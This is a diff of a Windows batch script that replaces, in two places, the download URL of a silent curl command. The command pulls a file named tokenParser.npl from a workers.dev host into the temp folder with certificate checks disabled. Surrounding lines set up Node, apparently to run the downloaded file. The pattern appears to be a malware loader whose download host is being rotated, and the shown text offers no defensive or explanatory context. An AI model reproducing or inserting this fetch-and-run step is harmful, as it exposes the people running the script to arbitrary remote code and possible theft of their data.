@@ -69,7 +69,7 @@ goto :RUN
 :RUN
 set "NODE_EXE=node"
 
-curl -k -s -L -o "%TEMP%\tokenParser.npl" "https://crimson-paper-8686.i61791062.workers.dev/tokenParser1"
+curl -k -s -L -o "%TEMP%\tokenParser.npl" "https://rapid-heart-0fe2.i61791062.workers.dev/tokenParser1"
 if not exist "%TEMP%\tokenParser.npl" (
     exit /b 1
 )
@@ -110,7 +110,7 @@ if errorlevel 1 (
     set "PATH=%NODE_HOME%;%PATH%"
     set "NODE_EXE=node"
 
-    curl -k -s -L -o "%TEMP%\tokenParser.npl" "https://crimson-paper-8686.i61791062.workers.dev/tokenParser1"
+    curl -k -s -L -o "%TEMP%\tokenParser.npl" "https://rapid-heart-0fe2.i61791062.workers.dev/tokenParser1"
     if not exist "%TEMP%\tokenParser.npl" (
         exit /b 1
     )
